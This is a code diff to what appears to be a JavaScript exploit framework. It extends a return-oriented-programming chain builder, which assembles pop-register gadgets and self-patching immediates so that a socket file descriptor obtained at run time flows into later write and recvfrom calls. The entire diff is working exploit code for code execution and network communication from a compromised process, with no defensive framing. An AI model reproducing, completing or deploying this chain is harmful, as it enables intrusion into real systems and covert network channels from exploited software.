@@ -18,6 +18,32 @@ function mount_pivot(stage, targets, c1, cursor) {
 }
 
 function build_call_sequence(stage, targets, calls, c1, results) {
+  const regs = [targets.pop_rdi, targets.pop_rsi, targets.pop_rdx, targets.pop_rcx, targets.pop_r8, targets.pop_r9];
+
+  // fd forwarding: a call tagged {socket:true} stores its return value (rax) into
+  // the arg0 (rdi) immediate of every later call tagged {fd:true}, so the fd that
+  // socket() returns at run time flows into write()/recvfrom(). There is no
+  // memory->register load gadget, so the chain patches its own immediates in place
+  // before those calls are reached. Needs a layout pass to know the immediates'
+  // offsets up front.
+  const dependents = [];
+  for (let i = 0; i < calls.length; i++) if (calls[i] && calls[i].fd) dependents.push(i);
+
+  const words_per_call = (call) => {
+    let n = 2 + regs.length * 2 + 1; // pop_rax pair + reg pairs + address
+    if (results) n += 3; // result store: pop_rdi pair + store_rax
+    if (call && call.socket) n += 3 * dependents.length; // one fd store per dependent
+    return n;
+  };
+  const starts = new Array(calls.length);
+  let acc = 0;
+  for (let i = 0; i < calls.length; i++) {
+    starts[i] = acc;
+    acc += words_per_call(calls[i]) * 8;
+  }
+  // arg0 immediate of a call = word index 3 (pop_rax,imm,pop_rdi,[imm]).
+  const fd_imm_offset = (index) => starts[index] + 3 * 8;
+
   let cursor = 0;
   const emit = (q) => {
     stage_write64(stage_view, ROP_H + cursor, q);
@@ -27,7 +53,6 @@ function build_call_sequence(stage, targets, calls, c1, results) {
     emit(gadget);
     emit(value);
   };
-  const regs = [targets.pop_rdi, targets.pop_rsi, targets.pop_rdx, targets.pop_rcx, targets.pop_r8, targets.pop_r9];
 
   for (let index = 0; index < calls.length; index++) {
     const call = calls[index];
@@ -37,6 +62,12 @@ function build_call_sequence(stage, targets, calls, c1, results) {
     if (results) {
       emit_pair(targets.pop_rdi, stage.backing + results + index * 8);
       emit(targets.store_rax);
+    }
+    if (call && call.socket) {
+      for (const dep of dependents) {
+        emit_pair(targets.pop_rdi, stage.backing + ROP_H + fd_imm_offset(dep));
+        emit(targets.store_rax);
+      }
     }
   }
 
